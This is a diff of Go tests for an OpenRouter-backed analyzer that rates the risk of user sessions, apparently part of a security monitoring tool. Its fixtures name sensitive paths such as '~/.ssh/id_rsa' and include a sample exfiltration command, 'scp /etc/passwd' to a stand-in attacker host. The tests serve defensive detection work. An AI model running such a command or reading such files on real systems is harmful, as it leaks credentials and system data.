@@ -9,9 +9,9 @@ import (
 	"testing"
 )
 
-func TestOpenAICompatibleAnalyze(t *testing.T) {
+func TestOpenRouterAnalyze(t *testing.T) {
 	var seenAuth string
-	var seenBody chatRequest
+	var seenBody seenChatRequest
 	server := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		seenAuth = r.Header.Get("Authorization")
 		if r.URL.Path != "/chat/completions" {
@@ -26,7 +26,7 @@ func TestOpenAICompatibleAnalyze(t *testing.T) {
 	}))
 	defer server.Close()
 
-	client := OpenAICompatible{BaseURL: server.URL, APIKey: "secret"}
+	client := OpenRouter{BaseURL: server.URL, APIKey: "secret"}
 	result, err := client.Analyze(context.Background(), AnalysisRequest{
 		SessionID:       "s1",
 		Username:        "alice",
@@ -54,6 +54,9 @@ func TestOpenAICompatibleAnalyze(t *testing.T) {
 	if seenBody.ReasoningEffort != "low" {
 		t.Fatalf("ReasoningEffort = %q", seenBody.ReasoningEffort)
 	}
+	if seenBody.ResponseFormat.Type != "json_object" {
+		t.Fatalf("ResponseFormat.Type = %q", seenBody.ResponseFormat.Type)
+	}
 	body, err := json.Marshal(seenBody)
 	if err != nil {
 		t.Fatalf("Marshal() error = %v", err)
@@ -65,8 +68,8 @@ func TestOpenAICompatibleAnalyze(t *testing.T) {
 	}
 }
 
-func TestOpenAICompatibleAnalyzeIncludesSessionSummaries(t *testing.T) {
-	var seenBody chatRequest
+func TestOpenRouterAnalyzeIncludesSessionSummaries(t *testing.T) {
+	var seenBody seenChatRequest
 	server := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		if err := json.NewDecoder(r.Body).Decode(&seenBody); err != nil {
 			t.Fatalf("Decode() error = %v", err)
@@ -77,7 +80,7 @@ func TestOpenAICompatibleAnalyzeIncludesSessionSummaries(t *testing.T) {
 	}))
 	defer server.Close()
 
-	client := OpenAICompatible{BaseURL: server.URL}
+	client := OpenRouter{BaseURL: server.URL}
 	_, err := client.Analyze(context.Background(), AnalysisRequest{
 		SessionID:       "s2",
 		Username:        "alice",
@@ -112,7 +115,7 @@ func TestOpenAICompatibleAnalyzeIncludesSessionSummaries(t *testing.T) {
 	}
 }
 
-func TestOpenAICompatibleAnalyzeRejectsInvalidRisk(t *testing.T) {
+func TestOpenRouterAnalyzeRejectsInvalidRisk(t *testing.T) {
 	server := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		w.Header().Set("Content-Type", "application/json")
 		w.WriteHeader(http.StatusOK)
@@ -120,7 +123,7 @@ func TestOpenAICompatibleAnalyzeRejectsInvalidRisk(t *testing.T) {
 	}))
 	defer server.Close()
 
-	client := OpenAICompatible{BaseURL: server.URL}
+	client := OpenRouter{BaseURL: server.URL}
 	_, err := client.Analyze(context.Background(), AnalysisRequest{
 		SessionID: "s1",
 		Username:  "alice",
@@ -132,4 +135,77 @@ func TestOpenAICompatibleAnalyzeRejectsInvalidRisk(t *testing.T) {
 	if !strings.Contains(err.Error(), "risk_level") {
 		t.Fatalf("Analyze() error = %v", err)
 	}
+}
+
+func TestOpenRouterAnalyzeNormalizesSensitiveDataObserved(t *testing.T) {
+	tests := []struct {
+		name    string
+		content string
+		want    string
+	}{
+		{
+			name:    "boolean false",
+			content: `{"summary":"ok","risk_level":"low","confidence":"high","sensitive_data_observed":false,"findings":[]}`,
+			want:    "none",
+		},
+		{
+			name:    "array of strings",
+			content: `{"summary":"keys read","risk_level":"high","confidence":"high","sensitive_data_observed":["~/.ssh/id_rsa","/etc/passwd"],"findings":[]}`,
+			want:    "~/.ssh/id_rsa, /etc/passwd",
+		},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			result, err := decodeAnalysisResult(tt.content)
+			if err != nil {
+				t.Fatalf("decodeAnalysisResult() error = %v", err)
+			}
+			if result.SensitiveDataObserved != tt.want {
+				t.Fatalf("SensitiveDataObserved = %q, want %q", result.SensitiveDataObserved, tt.want)
+			}
+		})
+	}
+}
+
+func TestOpenRouterAnalyzeNormalizesFindingStringLists(t *testing.T) {
+	result, err := decodeAnalysisResult(`{
+		"summary":"exfiltration",
+		"risk_level":"high",
+		"confidence":"high",
+		"sensitive_data_observed":"possible",
+		"findings":[{
+			"rule_name":"data_exfiltration",
+			"command":"scp /etc/passwd attacker@example.invalid:/tmp/passwd",
+			"risk_level":"high",
+			"categories":"exfiltration",
+			"attack_techniques":"T1041",
+			"evidence":"External transfer"
+		}]
+	}`)
+	if err != nil {
+		t.Fatalf("decodeAnalysisResult() error = %v", err)
+	}
+	if len(result.Findings) != 1 {
+		t.Fatalf("Findings = %#v", result.Findings)
+	}
+	finding := result.Findings[0]
+	if len(finding.Categories) != 1 || finding.Categories[0] != "exfiltration" {
+		t.Fatalf("Categories = %#v", finding.Categories)
+	}
+	if len(finding.AttackTechniques) != 1 || finding.AttackTechniques[0] != "T1041" {
+		t.Fatalf("AttackTechniques = %#v", finding.AttackTechniques)
+	}
+}
+
+type seenChatRequest struct {
+	ResponseFormat struct {
+		Type string `json:"type"`
+	} `json:"response_format"`
+	Model           string `json:"model"`
+	ReasoningEffort string `json:"reasoning_effort"`
+	Messages        []struct {
+		Role    string `json:"role"`
+		Content string `json:"content"`
+	} `json:"messages"`
 }
